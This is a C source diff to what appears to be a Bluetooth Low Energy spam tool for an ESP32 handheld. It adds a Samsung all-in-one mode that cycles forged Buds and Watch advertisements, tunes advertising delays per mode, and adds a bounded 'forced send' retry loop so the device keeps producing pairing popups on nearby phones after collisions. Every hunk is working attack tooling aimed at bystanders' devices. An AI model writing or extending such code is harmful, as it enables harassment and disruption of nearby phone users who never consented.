@@ -21,9 +21,10 @@ static const char* attack_short_names[] = {
     [BleSpamAttackPairSpam] = "Pair Spam",
     [BleSpamAttackPairSpamRickroll] = "Pair Spam Rickroll",
     [BleSpamAttackPairSpamCustom] = "Pair Spam Custom",
-    [BleSpamAttackGoogleSink] = "Google Sink",
+    [BleSpamAttackGoogleSink] = "Google All-In-One",
     [BleSpamAttackKitchenSink] = "Kitchen Sink",
     [BleSpamAttackAppleSink] = "Apple All-In-One",
+    [BleSpamAttackSamsungSink] = "Samsung All-In-One",
 };
 
 /* Apple sink: the same step scheme as the Kitchen Sink (family = step % COUNT,
@@ -271,6 +272,22 @@ static uint8_t build_next_payload(BleSpamApp* app, uint8_t* buf) {
         }
         break;
     }
+    case BleSpamAttackSamsungSink: {
+        /* Samsung all-in-one: Buds <-> Watch alternating, each walking its
+         * own model list. */
+        uint16_t step = app->current_index++;
+        if((step % 2u) == 0u) {
+            uint16_t idx = (uint16_t)((step / 2u) % SAMSUNG_BUDS_COUNT);
+            name = samsung_buds[idx].name;
+            len = ble_spam_build_samsung_buds(
+                buf, samsung_buds[idx].r, samsung_buds[idx].g, samsung_buds[idx].b);
+        } else {
+            uint16_t idx = (uint16_t)((step / 2u) % SAMSUNG_WATCH_COUNT);
+            name = samsung_watches[idx].name;
+            len = ble_spam_build_samsung_watch(buf, samsung_watches[idx].watch_id);
+        }
+        break;
+    }
     default:
         break;
     }
@@ -304,13 +321,10 @@ static bool spam_attack_needs_connection(BleSpamAttackType type) {
 /* One advertising cycle: rotate the address, set the payload, advertise it.
  * Returns the radio verdict instead of a bool so the caller can show *why* a
  * payload was refused (no free connection slot, stack down, ...). */
-static BleSpamHalResult spam_send_packet(BleSpamApp* app) {
-    /* Stack buffer, nothing allocated per packet: build_next_payload() never
-     * writes more than BLE_SPAM_ADV_DATA_MAX bytes (ble_spam_hal_adv_cycle()
-     * rejects anything longer before it touches the radio). */
-    uint8_t payload[BLE_SPAM_ADV_DATA_MAX];
-    uint8_t len = build_next_payload(app, payload);
-
+static BleSpamHalResult spam_send_built(
+    BleSpamApp* app,
+    const uint8_t* payload,
+    uint8_t len) {
     BleSpamHalResult res =
         ble_spam_hal_adv_cycle(payload, len, spam_attack_needs_connection(app->attack_type));
     if(res != BleSpamHalOk) {
@@ -335,6 +349,24 @@ static BleSpamHalResult spam_send_packet(BleSpamApp* app) {
     return BleSpamHalOk;
 }
 
+static BleSpamHalResult spam_send_packet(BleSpamApp* app) {
+    /* Stack buffer, nothing allocated per packet: build_next_payload() never
+     * writes more than BLE_SPAM_ADV_DATA_MAX bytes (ble_spam_hal_adv_cycle()
+     * rejects anything longer before it touches the radio). */
+    uint8_t payload[BLE_SPAM_ADV_DATA_MAX];
+    uint8_t len = build_next_payload(app, payload);
+    return spam_send_built(app, payload, len);
+}
+
+/* A refusal on a connectable payload is usually transient (the phone briefly
+ * held the one connection slot). Only a dead stack, missing HAL or bad payload
+ * is permanent; everything else is forced to keep rotating so T-Embed keeps
+ * producing popups like Cardputer instead of stopping on the first collision. */
+static bool spam_error_is_permanent(BleSpamHalResult res) {
+    return res == BleSpamHalErrNotStarted || res == BleSpamHalErrAdvData ||
+           res == BleSpamHalErrStackDown;
+}
+
 static int32_t spam_thread_fn(void* arg);
 
 static void spam_thread_start(BleSpamApp* app) {
@@ -351,18 +383,27 @@ static int32_t spam_thread_fn(void* arg) {
     ESP_LOGI(TAG, "Spam thread started (attack=%d)", app->attack_type);
 
     while(app->running) {
-        BleSpamHalResult res = spam_send_packet(app);
-        if(res != BleSpamHalOk) {
-            /* One attempt per packet and no retry loop: a refused start means
-             * this payload cannot be advertised (a peer holds the one
-             * connection slot, the stack went down, the controller refused
-             * it). Stop and let the scene show the reason on its next tick,
-             * instead of spinning HCI commands while the screen keeps
-             * counting packets that never went out. */
+        uint8_t payload[BLE_SPAM_ADV_DATA_MAX];
+        uint8_t len = build_next_payload(app, payload);
+        BleSpamHalResult res = BleSpamHalOk;
+
+        /* Forced send: retry the same payload before moving on, so a brief
+         * connection-slot collision does not drop a list entry or kill the
+         * thread. Bounded retries keep the UI alive if the radio is truly
+         * busy; after that the rotation advances to the next payload. */
+        for(uint8_t attempt = 0; attempt < 3 && app->running; attempt++) {
+            res = spam_send_built(app, payload, len);
+            if(res == BleSpamHalOk) break;
             app->adv_error = res;
-            app->running = false;
-            break;
+            if(spam_error_is_permanent(res)) {
+                app->running = false;
+                break;
+            }
+            if(attempt + 1 < 3) furi_delay_ms(20);
         }
+
+        if(!app->running) break;
+        if(res == BleSpamHalOk) app->adv_error = BleSpamHalOk;
         furi_delay_ms(app->delay_ms);
     }
 
@@ -397,10 +438,17 @@ void ble_spam_scene_running_on_enter(void* context) {
      * between two advertising events: the counter would climb while nothing
      * left the antenna.
      *
-     * 100 ms for every mode: fast enough for a full family rotation inside the
-     * target's scan window, and slower than the 50 ms setting that made the
-     * payloads swap before a scanner could render them. */
+     * 100 ms for the plain modes and Apple All-In-One: fast enough for a full
+     * family rotation inside the target's scan window, and slower than the
+     * 50 ms setting that made the payloads swap before a scanner could render
+     * them. Google All-In-One starts at 250 ms and Samsung at 500 ms; the speed
+     * keys still move along the ladder from there. */
     app->delay_ms = speed_steps[1];
+    if(app->attack_type == BleSpamAttackGoogleSink) {
+        app->delay_ms = 250;
+    } else if(app->attack_type == BleSpamAttackSamsungSink) {
+        app->delay_ms = 500;
+    }
     app->current_index = 0;
     app->current_device[0] = '\0';
 
@@ -421,10 +469,13 @@ void ble_spam_scene_running_on_enter(void* context) {
     BleSpamHalResult first = spam_send_packet(app);
     app->start_ms = ((uint32_t)esp_timer_get_time() - start_begin_us) / 1000;
     if(first != BleSpamHalOk) {
-        /* Report the refusal on this frame instead of starting a thread that
-         * cannot transmit: the screen shows the reason and stays on the
-         * running view so the user sees it (OK retries). */
         app->adv_error = first;
+        /* Transient slot collisions still start the thread so it can force
+         * retries; only a permanent radio failure stays on the retry screen. */
+        if(!spam_error_is_permanent(first)) {
+            app->running = true;
+            spam_thread_start(app);
+        }
     } else {
         app->running = true;
         spam_thread_start(app);
@@ -485,8 +536,10 @@ static bool spam_resume(BleSpamApp* app) {
     BleSpamHalResult res = spam_send_packet(app);
     if(res != BleSpamHalOk) {
         app->adv_error = res;
-        app->running = false;
-        return false;
+        if(spam_error_is_permanent(res)) {
+            app->running = false;
+            return false;
+        }
     }
     app->running = true;
     spam_thread_start(app);
